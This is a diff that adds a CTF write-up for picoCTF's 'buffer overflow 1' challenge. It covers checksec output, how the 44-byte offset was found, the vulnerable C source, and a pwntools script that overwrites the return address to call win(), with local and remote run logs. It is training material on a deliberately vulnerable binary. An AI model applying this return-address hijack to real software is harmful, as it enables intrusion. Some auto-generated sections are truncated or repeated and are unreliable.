@@ -1,0 +1,204 @@
+# Buffer Overflow 1
+
+> Companion write-up derived from a structured playbook.
+> Technique ID: `TECH-ABB1B2751929A18D`
+> Repository: RazEini/ctf-writeups
+> Original path: picoCTF/Binary_Exploitation/buffer overflow 1/README.md
+> Source: https://github.com/RazEini/ctf-writeups/blob/3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40/picoCTF/Binary_Exploitation/buffer%20overflow%201/README.md
+> License: MIT
+> Validation: unverified
+> Verification: imported
+> Category: binary_exploitation
+
+**Category:** `binary_exploitation`
+**Subcategory:** `buffer_overflow`
+**Platform:** picoCTF informational
+**Difficulty:** medium
+
+## Description
+
+The challenge presents a 32-bit ELF binary vulnerable to a stack-based buffer overflow. Unlike challenges requiring local variable modification, the goal here is to hijack execution flow by overwriting the saved return address on the stack to jump directly to an uncalled win() function.
+
+## Concept
+
+Inspecting the provided source code (vuln.c) reveals the use of the unsafe gets() function inside vuln(): Offset Identification: Generated a unique 100-byte De Bruijn sequence in GDB/GEF (pattern create 100). Executing the binary with this input caused a crash at EIP = 0x62616161. Inspecting the offset via pattern offset 0x62616161 (or cyclic_find in pwntools) confirmed the exact return address offset at 44 bytes. Target Address: Disassembling the binary with GDB (print win) yields the static address of win(): 0x080491f6.
+
+## Objective
+
+Reproduce the documented solution for Buffer Overflow 1 and recover the flag.
+
+## Prerequisites
+
+- Since modern Linux distribution environments (such as Ubuntu 24.04 / WSL2) are 64-bit by default, attempting to run or test 32-bit ELF binaries locally can result in FileNotFoundError or execution failures due to missing dynamic linkers and C standard libraries. To enable cross-architecture support for local debugging: Install: sudo apt install -y libc6:i386 libstdc++6:i386
+
+## Validation Notes
+
+Extracted from a public write-up; not independently reproduced or executed in a challenge environment.
+
+## Indicators
+
+- Mitigations & Binary Protections
+- Environment Setup (32-bit Support on 64-bit Systems)
+- Vulnerability Analysis
+- Stack Layout
+
+## Tools
+
+python, pwntools, gdb, checksec, file
+
+## Phases
+
+### analysis: Mitigations & Binary Protections
+
+The absence of Stack Canaries and PIE (Position Independent Executable) allows crafting a deterministic exploit payload using static memory addresses.
+
+```bash
+gdb ./vuln
+gef> checksec
+[+] checksec for './vuln'
+Canary                        : ✘  # Stack Canary disabled -> Allows return address overwriting
+NX                            : ✘  # Non-Executable stack disabled -> Code execution on stack is possible
+PIE                           : ✘  # Position Independent Executable disabled -> Static win() address (0x080491f6)
+Fortify                       : ✘  # Compile-time buffer checks disabled
+RelRO                         : Partial # Global Offset Table (GOT) is partially protected
+```
+
+### analysis: Environment Setup (32-bit Support on 64-bit Systems)
+
+Since modern Linux distribution environments (such as Ubuntu 24.04 / WSL2) are 64-bit by default, attempting to run or test 32-bit ELF binaries locally can result in FileNotFoundError or execution failures due to missing dynamic linkers and C standard libraries. To enable cross-architecture support for local debugging:
+
+```bash
+# Enable i386 architecture support and install required 32-bit runtime C libraries
+sudo dpkg --add-architecture i386
+sudo apt update
+sudo apt install -y libc6:i386 libstdc++6:i386
+```
+
+### analysis: Vulnerability Analysis
+
+Inspecting the provided source code (vuln.c) reveals the use of the unsafe gets() function inside vuln(): Offset Identification: Generated a unique 100-byte De Bruijn sequence in GDB/GEF (pattern create 100). Executing the binary with this input caused a crash at EIP = 0x62616161. Inspecting the offset via pattern offset 0x62616161 (or cyclic_find in pwntools) confirmed the exact return address offset at 44 bytes. Target Address: Disassembling the binary with GDB (print win) yields the static ad
+
+```c
+void win() {
+    char buf[FLAGSIZE];
+    FILE *f = fopen("flag.txt", "r");
+    if (f == NULL) {
+        printf("Please create 'flag.txt' in this directory with your own debugging flag.\n");
+        exit(0);
+    }
+    fgets(buf, FLAGSIZE, f);
+    printf(buf);
+}
+
+void vuln() {
+    char buf[BUFSIZE];
+    gets(buf);
+    printf("Okay, time to return... Fingers Crossed... Jumping to 0x%x\n", get_return_address());
+}
+```
+
+**Expected:** reveals the use of the unsafe gets() function inside vuln(): Offset Identification: Generated a unique 100-byte De Bruijn sequence in GDB/GEF (pattern create 100).
+
+### analysis: Stack Layout
+
+To hijack execution flow: 1. Send 44 bytes of dummy padding ('A' x 44) to fill the stack buffer up to the return address. 2. Append the address of win() (0x080491f6) encoded as a 32-bit integer in little-endian byte order (\xf6\x91\x04\x08). 3. Send the payload to replace the function's saved return address, causing vuln() to return directly into win().
+
+**Expected:** [ High Memory ]
++-----------------------+
+|  win() Address        | <-- Overwrites Saved EIP (4 bytes: 0x080491f6)
++-----------------------+
+|  Saved EBP            | <-- Overwritten (4 bytes)
++-----------------------+
+|  Padding ('A' * 40)   | <-- Fills buf[BUFSIZE]
++-----------------------+
+[ Low Memory  ]
+
+### exploitation: Exploit Script (`solve.py`)
+
+Usage:
+
+```python
+from pwn import *
+
+# Allows running locally ($python3 solve.py LOCAL) or remotely ($ python3 solve.py)
+if args.LOCAL:
+    r = process('./vuln')
+else:
+    # Update host and port according to the active instance
+    r = remote('saturn.picoctf.net', 60649)
+
+# Address of win() function extracted via GDB
+win_addr = 0x080491f6
+
+# Construct payload: 44 bytes padding + win() address in 32-bit little-endian
+payload = b'A' * 44 + p32(win_addr)
+
+# Send payload when prompted
+r.recvuntil(b'Please enter your string: ')
+r.sendline(payload)
+
+# Receive and display output
+print(r.recvall().decode())
+```
+
+### exploitation: Exploit Script (`solve.py`) (command 2)
+
+Usage:
+
+```bash
+# Run against remote server
+python3 solve.py
+
+# Run locally
+python3 solve.py LOCAL
+```
+
+### analysis: Local Testing (Dry Run)
+
+Before attacking the remote server, local verification ensures the payload logic correctly redirects execution flow. Creating a dummy flag file simulates remote file access: Note on SIGSEGV (Crash): The local run terminates with SIGSEGV (pid 1515) after printing the flag. This is expected behavior: win() is called via return address hijacking without a valid saved stack frame/return address to transition back to, causing the process to crash upon returning from win().
+
+```bash
+echo "<REDACTED_FLAG>" > flag.txt
+python3 solve.py LOCAL
+[+] Starting local process './vuln': pid 1515
+[+] Receiving all data: Done (90B)
+[*] Process './vuln' stopped with exit code -11 (SIGSEGV) (pid 1515)
+
+Okay, time to return... Fingers Crossed... Jumping to 0x80491f6
+<REDACTED_FLAG>
+```
+
+**Expected:** return address hijacking without a valid saved stack frame/return address to transition back to, causing the process to crash upon returning from win().
+
+### exploitation: Remote Exploitation
+
+Executing the exploit script against the remote picoCTF instance retrieves the real flag:
+
+```bash
+python3 solve.py
+[+] Opening connection to saturn.picoctf.net on port : Done
+[+] Receiving all data: Done
+[*] Closed connection to saturn.picoctf.net port 
+
+Okay, time to return... Fingers Crossed... Jumping to 0x80491f6
+<REDACTED_FLAG>
+```
+
+## Lessons Learned
+
+- Control Flow Hijacking: Overwriting the saved instruction pointer (EIP) allows redirecting execution flow to arbitrary target functions or shellcode.
+- Cross-Architecture Support: Executing 32-bit ELF binaries on 64-bit Linux hosts requires system-level multiarch libraries (libc6:i386).
+- Data Packing & Endianness: Memory addresses must be packed in 32-bit Little-Endian format (p32()) to match x86 architecture constraints.
+- Local Validation Workflow: Utilizing mock files (flag.txt) and process execution flags (LOCAL) ensures local payload stability prior to remote network deployment.
+- Protections Analysis: Checking binaries via checksec determines whether exploit vectors can rely on fixed memory offsets (No PIE / No Canary).
+- Exploit Stability & Stack Alignment: Redirecting control flow to execution primitives like win() without repairing the stack pointer ($ESP) or handling the exit frame will retrieve the flag successfully but result in a process crash.
+
+## Source
+
+- Repository: `RazEini/ctf-writeups`
+- Path: `picoCTF/Binary_Exploitation/buffer overflow 1/README.md`
+- Commit: `3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40`
+- URL: https://github.com/RazEini/ctf-writeups/blob/3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40/picoCTF/Binary_Exploitation/buffer%20overflow%201/README.md
+
+This companion is a derived methodology document, not a copy of the
+original article. See the source URL for the author's full text.
